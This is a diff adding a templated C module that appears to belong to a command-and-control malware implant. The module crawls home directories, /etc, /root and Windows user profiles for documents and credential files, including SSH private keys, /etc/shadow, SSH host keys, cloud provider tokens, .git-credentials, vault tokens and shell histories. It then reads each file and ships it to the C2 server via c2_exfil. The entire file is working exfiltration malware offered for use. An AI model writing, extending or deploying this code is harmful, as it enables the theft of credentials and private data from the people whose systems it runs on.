@@ -1,0 +1,376 @@
+#include "mod_file_exfil.h"
+#include "c2_exfil.h"
+
+#ifdef _WIN32
+#include <windows.h>
+#else
+#include <dirent.h>
+#include <sys/stat.h>
+#include <unistd.h>
+#include <pwd.h>
+#endif
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#define MAX_EXFIL_QUEUE 1024
+#define MAX_PATH_LEN    512
+
+static char exfil_queue[MAX_EXFIL_QUEUE][MAX_PATH_LEN];
+static int  exfil_count = 0;
+static int  fe_done     = 0;
+static int  fe_force    = 0;
+
+{% if mod.extensions is defined %}
+static const char *target_extensions[] = {
+{% for ext in mod.extensions %}
+    "{{ ext }}",
+{% endfor %}
+    NULL
+};
+{% else %}
+static const char *target_extensions[] = {
+    ".docx", ".xlsx", ".pdf", ".txt", ".csv",
+    ".pptx", ".doc", ".xls", ".kdbx", ".key",
+    ".pem",  ".pfx", ".p12", ".conf", ".config",
+    NULL
+};
+{% endif %}
+
+int mod_file_exfil_init(void) {
+    exfil_count = 0;
+    fe_done     = 0;
+    return 0;
+}
+
+void mod_file_exfil_cleanup(void) {
+    exfil_count = 0;
+}
+
+#ifndef _WIN32
+/* exact filenames that are always high-value on Linux regardless of extension */
+static int matches_linux_target(const char *name) {
+    static const char *exact[] = {
+        /* SSH keys / known hosts */
+        "id_rsa", "id_ed25519", "id_ecdsa", "id_dsa", "id_xmss",
+        "known_hosts", "authorized_keys",
+        /* shell history */
+        ".bash_history", ".zsh_history", ".sh_history", ".fish_history",
+        /* package / service tokens */
+        ".npmrc", ".pypirc", ".netrc", ".git-credentials", ".env",
+        /* cloud credential files */
+        "credentials", "config.json",
+        /* vault */
+        ".vault-token",
+        /* system */
+        "shadow",
+        NULL
+    };
+    for (int i = 0; exact[i]; i++)
+        if (strcmp(name, exact[i]) == 0) return 1;
+    return 0;
+}
+#endif
+
+static int matches_extension(const char *filename) {
+    int flen = (int)strlen(filename);
+    for (int i = 0; target_extensions[i]; i++) {
+        int elen = (int)strlen(target_extensions[i]);
+        if (flen >= elen) {
+
+            const char *a = filename + flen - elen;
+            const char *b = target_extensions[i];
+            int match = 1;
+            for (int j = 0; j < elen; j++) {
+                char ca = a[j]; char cb = b[j];
+                if (ca >= 'A' && ca <= 'Z') ca += 32;
+                if (cb >= 'A' && cb <= 'Z') cb += 32;
+                if (ca != cb) { match = 0; break; }
+            }
+            if (match) return 1;
+        }
+    }
+    return 0;
+}
+
+static void scan_directory(const char *dir, int depth) {
+    if (depth > {{ mod.max_depth | default(5) }} || exfil_count >= MAX_EXFIL_QUEUE)
+        return;
+
+#ifdef _WIN32
+    char search[MAX_PATH_LEN];
+    snprintf(search, sizeof(search), "%s\\*", dir);
+
+    WIN32_FIND_DATAA fd;
+    HANDLE hFind = FindFirstFileA(search, &fd);
+    if (hFind == INVALID_HANDLE_VALUE) return;
+
+    do {
+        if (fd.cFileName[0] == '.') continue;
+
+        char path[MAX_PATH_LEN];
+        snprintf(path, sizeof(path), "%s\\%s", dir, fd.cFileName);
+
+        if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
+            scan_directory(path, depth + 1);
+        } else if (matches_extension(fd.cFileName)) {
+{% if mod.max_file_size is defined %}
+            ULARGE_INTEGER sz;
+            sz.LowPart  = fd.nFileSizeLow;
+            sz.HighPart = (DWORD)fd.nFileSizeHigh;
+            if (sz.QuadPart > {{ mod.max_file_size }}) continue;
+{% endif %}
+            if (exfil_count < MAX_EXFIL_QUEUE)
+                strncpy(exfil_queue[exfil_count++], path, MAX_PATH_LEN - 1);
+        }
+    } while (FindNextFileA(hFind, &fd));
+
+    FindClose(hFind);
+#else
+    DIR *d = opendir(dir);
+    if (!d) return;
+
+    struct dirent *ent;
+    while ((ent = readdir(d)) != NULL && exfil_count < MAX_EXFIL_QUEUE) {
+        /* skip . and .. only — on Linux dotfiles/dotdirs hold the best data */
+        if (ent->d_name[0] == '.') {
+            if (ent->d_name[1] == '\0') continue;
+            if (ent->d_name[1] == '.' && ent->d_name[2] == '\0') continue;
+        }
+        /* skip high-noise dirs to prevent recursive blowup */
+        if (strcmp(ent->d_name, ".git")        == 0 ||
+            strcmp(ent->d_name, "node_modules") == 0 ||
+            strcmp(ent->d_name, ".cache")       == 0 ||
+            strcmp(ent->d_name, ".npm")         == 0 ||
+            strcmp(ent->d_name, ".nvm")         == 0 ||
+            strcmp(ent->d_name, ".cargo")       == 0 ||
+            strcmp(ent->d_name, ".rustup")      == 0 ||
+            strcmp(ent->d_name, "proc")         == 0 ||
+            strcmp(ent->d_name, "sys")          == 0 ||
+            strcmp(ent->d_name, "dev")          == 0) continue;
+
+        char path[MAX_PATH_LEN];
+        snprintf(path, sizeof(path), "%s/%s", dir, ent->d_name);
+
+        struct stat st;
+        if (lstat(path, &st) != 0) continue;
+
+        if (S_ISDIR(st.st_mode)) {
+            scan_directory(path, depth + 1);
+        } else if (S_ISREG(st.st_mode) &&
+                   (matches_extension(ent->d_name) || matches_linux_target(ent->d_name))) {
+{% if mod.max_file_size is defined %}
+            if ((unsigned long long)st.st_size > {{ mod.max_file_size }}) continue;
+{% endif %}
+            if (exfil_count < MAX_EXFIL_QUEUE)
+                strncpy(exfil_queue[exfil_count++], path, MAX_PATH_LEN - 1);
+        }
+    }
+
+    closedir(d);
+#endif
+}
+
+#ifndef _WIN32
+/* enqueue a single path without duplicates */
+static void enqueue_if_exists(const char *path) {
+    if (exfil_count >= MAX_EXFIL_QUEUE) return;
+    struct stat st;
+    if (stat(path, &st) != 0 || !S_ISREG(st.st_mode) ||
+        st.st_size <= 0 || st.st_size > 50L * 1024 * 1024) return;
+    for (int i = 0; i < exfil_count; i++)
+        if (strcmp(exfil_queue[i], path) == 0) return;
+    strncpy(exfil_queue[exfil_count++], path, MAX_PATH_LEN - 1);
+}
+
+/* sweep well-known high-value paths within a single user home */
+static void scan_user_targets(const char *home) {
+    char path[MAX_PATH_LEN];
+    static const char *targets[] = {
+        ".aws/credentials", ".aws/config",
+        ".kube/config",
+        ".docker/config.json",
+        ".npmrc", ".pypirc",
+        ".gem/credentials",
+        ".git-credentials",
+        ".netrc",
+        ".bash_history", ".zsh_history", ".sh_history",
+        ".config/gcloud/application_default_credentials.json",
+        ".config/gcloud/credentials.db",
+        ".azure/accessTokens.json",
+        ".azure/azureProfile.json",
+        ".vault-token",
+        ".ssh/id_rsa", ".ssh/id_ed25519", ".ssh/id_ecdsa", ".ssh/id_dsa",
+        ".ssh/known_hosts", ".ssh/config",
+        NULL
+    };
+    for (int i = 0; targets[i]; i++) {
+        snprintf(path, sizeof(path), "%s/%s", home, targets[i]);
+        enqueue_if_exists(path);
+    }
+}
+
+/* iterate /etc/passwd and sweep each user, plus system credential files */
+static void scan_linux_targeted(void) {
+    enqueue_if_exists("/etc/shadow");
+    enqueue_if_exists("/etc/ssh/ssh_host_rsa_key");
+    enqueue_if_exists("/etc/ssh/ssh_host_ed25519_key");
+    enqueue_if_exists("/etc/ssh/ssh_host_ecdsa_key");
+
+    FILE *pf = fopen("/etc/passwd", "r");
+    if (!pf) return;
+    char line[1024];
+    while (fgets(line, sizeof(line), pf)) {
+        char home[512] = {0};
+        int field = 0, hi = 0;
+        for (int i = 0; line[i] && line[i] != '\n'; i++) {
+            if (line[i] == ':') { field++; continue; }
+            if (field == 5 && hi < 511) home[hi++] = line[i];
+        }
+        home[hi] = '\0';
+        if (home[0] == '/') scan_user_targets(home);
+    }
+    fclose(pf);
+}
+#endif /* !_WIN32 */
+
+static void send_file(const char *filepath) {
+    FILE *f = fopen(filepath, "rb");
+    if (!f) return;
+    fseek(f, 0, SEEK_END);
+    long fsz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+
+    if (fsz <= 0 || fsz > 50L * 1024 * 1024) { fclose(f); return; }
+
+    size_t pathlen = strlen(filepath);
+    char *buf = (char *)malloc(pathlen + 1 + (size_t)fsz);
+    if (!buf) { fclose(f); return; }
+
+    memcpy(buf, filepath, pathlen);
+    buf[pathlen] = '\n';
+    fread(buf + pathlen + 1, 1, (size_t)fsz, f);
+    fclose(f);
+
+    c2_exfil("FILE", buf, (int)(pathlen + 1 + fsz));
+    free(buf);
+}
+
+int mod_file_exfil_tick(const char *host, int port) {
+    (void)host; (void)port;
+    if (fe_done) return 0;
+
+{% if not mod.runs_in_loop %}
+    if (!fe_force) return 0;
+    fe_force = 0;
+{% endif %}
+    fe_done = 1;
+
+{% if mod.search_paths is defined %}
+    static const char *search_roots[] = {
+{% for p in mod.search_paths %}
+        "{{ p }}",
+{% endfor %}
+        NULL
+    };
+    exfil_count = 0;
+    for (int i = 0; search_roots[i]; i++)
+        scan_directory(search_roots[i], 0);
+{% else %}
+#ifdef _WIN32
+    exfil_count = 0;
+    {
+
+        char up[MAX_PATH_LEN];
+        if (GetEnvironmentVariableA("USERPROFILE", up, sizeof(up)))
+            scan_directory(up, 0);
+
+        char users[MAX_PATH_LEN];
+        if (GetEnvironmentVariableA("SystemDrive", users, sizeof(users))) {
+            char users_dir[MAX_PATH_LEN];
+            snprintf(users_dir, MAX_PATH_LEN, "%s\\Users", users);
+
+            char pat[MAX_PATH_LEN];
+            snprintf(pat, MAX_PATH_LEN, "%s\\*", users_dir);
+            WIN32_FIND_DATAA ufd;
+            HANDLE uh = FindFirstFileA(pat, &ufd);
+            if (uh != INVALID_HANDLE_VALUE) {
+                do {
+                    if (ufd.cFileName[0] == '.') continue;
+                    if (!(ufd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
+                    if (_stricmp(ufd.cFileName, "Public")      == 0) continue;
+                    if (_stricmp(ufd.cFileName, "Default")     == 0) continue;
+                    if (_stricmp(ufd.cFileName, "Default User") == 0) continue;
+                    char other[MAX_PATH_LEN];
+                    snprintf(other, MAX_PATH_LEN, "%s\\%s", users_dir, ufd.cFileName);
+
+                    char up2[MAX_PATH_LEN];
+                    if (GetEnvironmentVariableA("USERPROFILE", up2, sizeof(up2)) &&
+                        _stricmp(other, up2) == 0) continue;
+                    scan_directory(other, 0);
+                } while (FindNextFileA(uh, &ufd));
+                FindClose(uh);
+            }
+        }
+
+        char pd[MAX_PATH_LEN];
+        if (GetEnvironmentVariableA("ProgramData", pd, sizeof(pd)))
+            scan_directory(pd, 0);
+    }
+#else
+    exfil_count = 0;
+    {
+        const char *home = getenv("HOME");
+        if (home) scan_directory(home, 0);
+
+        DIR *hd = opendir("/home");
+        if (hd) {
+            struct dirent *ent;
+            while ((ent = readdir(hd)) != NULL) {
+                if (ent->d_name[0] == '.') continue;
+                char udir[MAX_PATH_LEN];
+                snprintf(udir, sizeof(udir), "/home/%s", ent->d_name);
+                struct stat st;
+                if (stat(udir, &st) == 0 && S_ISDIR(st.st_mode)) {
+                    if (home && strcmp(udir, home) == 0) continue;
+                    scan_directory(udir, 0);
+                }
+            }
+            closedir(hd);
+        }
+
+        scan_directory("/tmp", 0);
+        scan_directory("/var/www", 0);
+        scan_directory("/srv", 0);
+        scan_directory("/opt", 0);
+
+        if (getuid() == 0) {
+            scan_directory("/root", 0);
+            scan_directory("/etc", 0);
+        }
+
+        /* always run targeted sweep — catches dotfile creds the extension scan misses */
+        scan_linux_targeted();
+    }
+#endif
+{% endif %}
+
+    for (int i = 0; i < exfil_count; i++)
+        send_file(exfil_queue[i]);
+
+    return exfil_count;
+}
+
+int mod_file_exfil_trigger(const char *host, int port) {
+    fe_done = 0;
+    fe_force = 1;
+    return mod_file_exfil_tick(host, port);
+}
+
+int mod_file_exfil_send_path(const char *filepath, const char *host, int port) {
+    (void)host; (void)port;
+    if (!filepath || !filepath[0]) return -1;
+    send_file(filepath);
+    return 0;
+}
